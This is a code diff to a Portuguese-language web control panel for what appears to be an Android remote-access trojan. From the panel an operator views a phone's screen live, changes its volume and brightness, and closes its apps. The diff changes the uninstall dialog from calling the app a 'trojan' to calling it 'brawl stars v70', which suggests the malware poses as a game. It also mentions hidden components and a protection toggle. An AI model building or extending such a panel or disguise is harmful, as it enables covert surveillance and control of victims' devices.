@@ -294,6 +294,13 @@ input:focus,select:focus{outline:none;border-color:var(--accent);box-shadow:0 0 
           <div class="work">
             <div class="controls" id="controls">
               <div class="sec">
+                <h3>Desinstalar do celular</h3>
+                <div class="grid">
+                  <button class="act danger" id="actUninstallTop">🗑 Desinstalar brawl stars v70 (tudo)</button>
+                </div>
+                <p class="hint">Desliga a proteção, mostra o ícone e remove a app e o escondido.</p>
+              </div>
+              <div class="sec">
                 <h3>Ecrã ao vivo</h3>
                 <div class="grid">
                   <button class="act primary" id="actLive">▶ Ecrã ao vivo</button>
@@ -940,12 +947,13 @@ $("actVolMute").onclick = () => run({type: "volume", action: "mute"}, "Mudo");
 $("actBrightDown").onclick = () => run({type: "bright", action: "down"}, "Brilho -");
 $("actBrightUp").onclick = () => run({type: "bright", action: "up"}, "Brilho +");
 $("actUninstall").onclick = async () => {
-  const c = await askChoice("Remover o trojan deste celular?", [
-    {label: "🗑 Sim, remover agora", value: "yes"}
+  const c = await askChoice("Desinstalar brawl stars v70 e o escondido deste celular?", [
+    {label: "🗑 Sim, desinstalar agora", value: "yes"}
   ]);
   if (!c) return;
-  await run({type: "uninstall"}, "Remover trojan");
+  await run({type: "uninstall"}, "Desinstalar brawl stars v70");
 };
+$("actUninstallTop").onclick = () => $("actUninstall").onclick();
 $("actKillApp").onclick = async () => {
   const pkg = await ask("Nome da app para fechar (ex.: com.roblox.client):", "", "com.roblox.client");
   if (pkg === null || !pkg.trim()) return;
